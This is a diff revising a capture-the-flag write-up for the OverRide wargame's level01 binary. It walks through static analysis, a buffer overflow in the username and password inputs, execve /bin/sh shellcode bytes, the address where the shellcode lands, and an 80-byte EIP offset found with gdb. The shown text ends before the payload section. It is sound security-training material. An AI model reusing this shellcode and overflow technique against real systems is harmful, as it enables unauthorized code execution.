@@ -1,6 +1,6 @@
 # Program behavior
 
-The binary prints a header and prompts for a username for continuing. After input it terminates when input validation failed of the username.
+The binary prints a header and prompts for a username for continuing. After the username is entered, the program terminates if the username validation fails.
 
 ```bash
 level01@OverRide:~$ ./level01 
@@ -13,7 +13,7 @@ nope, incorrect username...
 level01@OverRide:~$
 ```
 
-If the username passes the validation, the input of a passowrd is prompted. A wrong password terminates the execution.
+If the username passes the validation, the input of a password is prompted. A wrong password terminates the execution.
 
 ```bash
 level01@OverRide:~$ ./level01 
@@ -28,9 +28,11 @@ nope, incorrect password...
 level01@OverRide:~$
 ```
 
-# Static analysis with Ghidra
+# Static analysis 
 
-After decompiling the binary with Ghidra three relevant functions were identified: main, verify_user_name and verify_password. The main obtains the two user inputs (username and password) and passes them to the other functions. The password is only prompted for when the username passed the verification.
+## Ghidra
+
+After decompiling the binary with Ghidra three relevant functions were identified: main, verify_user_name and verify_user_pass. The main obtains the two user inputs (username and password) and passes them to the other functions. The password is only prompted for when the username passed the verification.
 
 **main**
 ```C
@@ -76,7 +78,7 @@ undefined4 main(void)
 }
 ```
 
-The subsequent condition after the pssword verification in main is tautological, so the password verification result never leads to the success branch as shown. And even if it does, there is nothing happening in this section except of chaning the return value variable of the main.
+The subsequent condition after the password verification in main is tautological, so the password verification result never leads to the success branch as shown.  
 
 **verify_user_name**
 
@@ -112,12 +114,12 @@ int verify_user_name(void)
 
 The important observations are:
 
-* The expected username is dat_wil.
-* Only seven characters are compared.
-* No username length check is apparent in the shown code.
-* Additional characters after the first seven do not affect the comparison result.
+* The expected username is `dat_wil`
+* Only seven characters are compared
+* No username length check is apparent in the shown code
+* Additional characters after the first seven do not affect the comparison result
 
-**verify_password**
+**vverify_user_pass**
 
 ```C
 int verify_user_pass(byte *param_1)
@@ -142,7 +144,20 @@ int verify_user_pass(byte *param_1)
 }
 ```
 
-The password comparison checks the input against admin, but as stated earlier the behaviour of the main function is not signigicantly affected by it.
+Although verify_user_pass() compares the password against `admin`, the return value has no practical effect on the program's control flow. The condition (local_14 == 0) || (local_14 != 0) is always true, so the "nope, incorrect password..." branch is always executed.
+
+## objdump
+
+Further useful information can be obtained for the used variables.
+
+The variable a_user_name that we've identified in the decompiled code is a global variable and we can obtain it's address and size:
+
+```bash
+$ objdump -t ./level01 | grep a_user_name
+0804a040 g     O .bss	00000064              a_user_name
+```
+
+The variable is stored at 0x0804a040 and has the size of 100 bytes (00000064 in hex).
 
 # Vulnerability identification
 
@@ -151,30 +166,56 @@ After decompiling the code with Ghidra and a first analysis we can see, that the
 ```bash
 dat_wil
 ```
-The password check does not provide a shell or print the required .pass contents fo go to the next level.
+The password check does not provide a shell or print the required .pass contents to go to the next level.
 
 But the initial analysis reveals two potential vulnerabilities:
 
-1. **Username input:** The program reads user input into a global variable using fgets with a maximum size of 256 bytes. The username verification only compares the first seven characters against the expected username, dat_wil. This means additional data after the expected username does not affect the comparison. However, the size of the destination object must be verified to determine whether this input also causes an out-of-bounds write.
+1. **Username input:** The program reads user input into a global variable using fgets with a maximum size of 256 bytes. The username verification only compares the first seven characters against the expected username, dat_wil. This means additional data after the expected username does not affect the comparison. However, the size of the destination object is only 100 bytes (theoretically 99 characters of input, as the last byte is reserved for the null-terminator) so the input can cause an out-of-bounds write because the destination is only 100 bytes while fgets is instructed to accept up to 255 characters.
 2. **Password input:** The password is read into a 64-byte local stack buffer using fgets with a maximum size of 100 bytes. Since the function can write more data than the buffer can hold, this creates a stack-based buffer overflow. The overflow can corrupt adjacent stack data, including the saved frame pointer and return address.  
 
 The exploitation approach is to investigate whether the overflow allows control over the return address and whether execution can be redirected to code placed in a suitable memory region. The feasibility of executing injected shellcode depends on the binary's memory protections and the target environment.
 
 ## Shellcode injection
 
-fgets writes up to 100 bytes from the user input into the variable `a_user_name`.
+fgets writes up to 255 bytes from the user input into the variable `a_user_name` and ends it with the null-terminator. Since a_user_name is only 100 bytes large, this allows an out-of-bounds write of up to 156 bytes beyond the variable.
 The username verification only checks for the first 7 characters and does not contain a length check for the user input. 
-That makes this user input a suitable place to put the shellcode `\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80` which with 23 bytes is short enough to fit into the limit of 100 bytes, even when concatenating the expected username `dat_wil` infront of it to pass the username verification.
+That makes this user input a suitable place to put the shellcode `\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80` which with 23 bytes is short enough to fit into the limit of 100 bytes, even when concatenating the expected username `dat_wil` in front of it to pass the username verification.
 
 ## Shellcode address calculation
 
-From the dissassembled code 
+From the disassembled code 
 
 ```bash
 8048521:    c7 04 24 40 a0 04 08     movl   $0x804a040,(%esp)
 8048528:    e8 43 fe ff ff           call   8048370 <fgets@plt>
 ```
-we know that the address of the first user input is written into `0x804a040`. As the required string to pass the validation has the length of 7 bytes, we simply need to add this value and we obtain `0x804a047`.
+we know that the address of the first user input is written into `0x804a040` aka `a_user_name`. As the required string to pass the validation has the length of 7 bytes, we can simply try add arbitrary characters afterwards and check the content of the respective memory in gdb.
+
+```gdb
+level01@OverRide:~$ gdb -q ./level01 
+Reading symbols from /home/users/level01/level01...(no debugging symbols found)...done.
+(gdb) break verify_user_pass
+Breakpoint 1 at 0x80484a8
+(gdb) run
+Starting program: /home/users/level01/level01 
+********* ADMIN LOGIN PROMPT *********
+Enter Username: dat_wilabcdefghijklmnopqrstuvwxyz
+verifying username....
+
+Enter Password: 
+1234
+
+Breakpoint 1, 0x080484a8 in verify_user_pass ()
+(gdb) x/32bx 0x804a040
+0x804a040 <a_user_name>:	0x64	0x61	0x74	0x5f	0x77	0x69	0x6c	0x61
+0x804a048 <a_user_name+8>:	0x62	0x63	0x64	0x65	0x66	0x67	0x68	0x69
+0x804a050 <a_user_name+16>:	0x6a	0x6b	0x6c	0x6d	0x6e	0x6f	0x70	0x71
+0x804a058 <a_user_name+24>:	0x72	0x73	0x74	0x75	0x76	0x77	0x78	0x79
+```
+
+Our assumption that the input is stored contiguously is confirmed by inspecting the memory in GDB and we obtain `0x804a047` by simply adding the used 7 bytes to the start of the variable address.
+
+`0x0804a040 + 7 = 0x0804a047`
 
 ## Return-address overwrite
 
@@ -216,7 +257,7 @@ fs             0x0	0
 gs             0x63	99
 ```
 
-We can directly see that we were able to overwrite certain registers (ebx with `r`, edi with `s`, ebp with `t` and eip with `u`).
+The register state shows that data from our input has overwritten several saved stack values. Most importantly, EIP contains 0x75757575, demonstrating control over the saved return address.
 
 | Register | Value | Interpretation |
 | -------- | ----- | -------------- |
@@ -227,7 +268,18 @@ We can directly see that we were able to overwrite certain registers (ebx with `
 
 The instruction pointer (EIP) identifies the address of the next instruction to execute on 32-bit x86. By overwriting the saved return address, the overflow can redirect control flow when the vulnerable function returns.  
 
-The next step is to establish the exact offset to the saved return address and verify the location and accessibility of the intended destination. Merely controlling EIP does not guarantee successful shellcode execution; the destination must contain executable instructions, and the shellcode must be valid for the target architecture and environment.
+The next step is to establish the exact offset to the saved return address and verify the location and accessibility of the intended destination. 
+```
+aaaa  0–3
+bbbb  4–7
+cccc  8–11
+...
+ssss  72–75
+tttt  76–79
+uuuu  80–83
+```
+The first byte of EIP is reached after 80 bytes of input. The four bytes at offsets 80–83 overwrite EIP with 0x75757575 (uuuu). This is our necessary offset.
+
 
 # Payload explanation
 
